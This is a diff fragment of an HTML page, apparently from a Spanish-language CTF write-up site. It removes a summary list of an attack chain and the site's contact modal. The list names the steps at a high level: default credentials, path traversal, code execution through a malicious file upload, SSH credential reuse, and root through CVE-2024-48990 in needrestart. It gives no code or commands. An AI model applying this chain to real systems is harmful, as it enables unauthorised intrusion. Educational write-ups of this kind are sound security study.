-              <li>
-                <strong>Reconocimiento:</strong> Identificación de servicios
-                HTTP (80) y SSH (22)
-              </li>
-              <li>
-                <strong>Enumeración:</strong> Acceso con credenciales por
-                defecto (admin:admin)
-              </li>
-              <li>
-                <strong>Análisis:</strong> Descarga y análisis del código fuente
-                de la aplicación
-              </li>
-              <li>
-                <strong>Path Traversal:</strong> Explotación de falta de
-                validación en nombres de archivo
-              </li>
-              <li>
-                <strong>RCE:</strong> Ejecución de código Python arbitrario
-                mediante subida de archivo malicioso
-              </li>
-              <li>
-                <strong>Pivoting:</strong> Reutilización de credenciales de base
-                de datos para SSH
-              </li>
-              <li>
-                <strong>Escalada:</strong> Explotación de CVE-2024-48990 en
-                needrestart para obtener root
-              </li>
-            </ul>
-          </div>
-
-          <p>
-            Este write-up tiene fines puramente educativos. Las técnicas
-            descritas solo deben ser utilizadas en entornos controlados y con
-            autorización explícita.
-          </p>
+        
         </div>
-      </div>
-    </main>
-
-    <!-- Contact Modal -->
-    <div id="contactModal" class="modal">
-      <div class="modal-overlay"></div>
-      <div class="modal-content">
-        <button class="modal-close" id="closeModal">
-          <svg viewBox="0 0 24 24">
-            <line x1="18" y1="6" x2="6" y2="18"></line>
-            <line x1="6" y1="6" x2="18" y2="18"></line>
-          </svg>
-        </button>
-
-        <div class="modal-header">
-          <div class="terminal-prompt">
-            <span class="prompt-symbol">$</span>
-            <span class="prompt-text">establishing_secure_connection...</span>
-            <span class="cursor-blink">_</span>
-          </div>
-          <h2>Canales de Comunicación Seguros</h2>
-          <p>Selecciona tu método preferido de contacto</p>
-        </div>
-
-        <div class="contact-channels">
-          <!-- Email Channel -->
-          <a href="mailto:n30xx7@gmail.com" class="channel-card">
-            <div class="channel-icon">
-              <svg viewBox="0 0 24 24">
-                <path
-                  d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"
-                ></path>
-                <polyline points="22,6 12,13 2,6"></polyline>
-              </svg>
-            </div>
-            <div class="channel-info">
-              <h3>[ENCRYPTED EMAIL]</h3>
-              <p class="channel-value">n30xx7@gmail.com</p>
-              <span class="channel-status">Respuesta en 24-48h</span>
-            </div>
-            <div class="channel-arrow">
-              <svg viewBox="0 0 24 24">
-                <line x1="5" y1="12" x2="19" y2="12"></line>
-                <polyline points="12 5 19 12 12 19"></polyline>
-              </svg>
-            </div>
-          </a>
-
-          <!-- LinkedIn Channel -->
-          <a
-            href="https://www.linkedin.com/in/ne0xx-18a9152a7"
-            target="_blank"
-            class="channel-card"
-          >
-            <div class="channel-icon">
-              <svg viewBox="0 0 24 24">
-                <path
-                  d="M16 8a6 6 0 0 1 6 6v7h-4v-7a2 2 0 0 0-2-2 2 2 0 0 0-2 2v7h-4v-7a6 6 0 0 1 6-6z"
-                ></path>
-                <rect x="2" y="9" width="4" height="12"></rect>
-                <circle cx="4" cy="4" r="2"></circle>
-              </svg>
-            </div>
-            <div class="channel-info">
-              <h3>[PROFESSIONAL NETWORK]</h3>
-              <p class="channel-value">LinkedIn Profile</p>
-              <span class="channel-status">Networking & Colaboración</span>
-            </div>
-            <div class="channel-arrow">
-              <svg viewBox="0 0 24 24">
-                <line x1="5" y1="12" x2="19" y2="12"></line>
-                <polyline points="12 5 19 12 12 19"></polyline>
-              </svg>
-            </div>
-          </a>
-
-          <!-- GitHub Channel -->
-          <a
-            href="https://github.com/Ne0X-Z"
-            target="_blank"
-            class="channel-card"
-          >
-            <div class="channel-icon">
-              <svg viewBox="0 0 24 24">
-                <path
-                  d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"
-                ></path>
-              </svg>
-            </div>
-            <div class="channel-info">
-              <h3>[CODE REPOSITORY]</h3>
-              <p class="channel-value">github.com/Ne0X-Z</p>
-              <span class="channel-status">Proyectos & Colaboración</span>
-            </div>
-            <div class="channel-arrow">
-              <svg viewBox="0 0 24 24">
-                <line x1="5" y1="12" x2="19" y2="12"></line>
-                <polyline points="12 5 19 12 12 19"></polyline>
-              </svg>
-            </div>
-          </a>
-
-          <!-- PGP Key -->
-          <div class="channel-card pgp-card">
-            <div class="channel-icon">
-              <svg viewBox="0 0 24 24">
-                <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
-                <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
-              </svg>
-            </div>
-            <div class="channel-info">
-              <h3>[PGP PUBLIC KEY]</h3>
-              <p class="channel-value">Comunicación cifrada disponible</p>
-              <span class="channel-status"
-                >Click para copiar la clave pública</span
-              >
-            </div>
-            <div class="channel-arrow">
-              <svg viewBox="0 0 24 24">
-                <polyline points="6 9 12 15 18 9"></polyline>
-              </svg>
-            </div>
-          </div>
-        </div>
-
-        <div class="modal-footer">
-          <div class="security-notice">
-            <svg viewBox="0 0 24 24">
-              <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
-            </svg>
-            <span
-              >Todas las comunicaciones son tratadas con confidencialidad</span
-            >
-          </div>
-        </div>
-      </div>
-    </div>
-
-    <!-- Notification Toast -->
-    <div id="notification" class="notification">
-      <div class="notification-content">
-        <svg class="notification-icon" viewBox="0 0 24 24">
-          <polyline points="20 6 9 17 4 12"></polyline>
-        </svg>
-        <span class="notification-text">Texto copiado</span>
-      </div>
-    </div>
-
-    <script src="../js/card-effects.js"></script>
-    <script src="../js/contact-modal.js"></script>
-  </body>
+  </article>
+</body>
 </html>
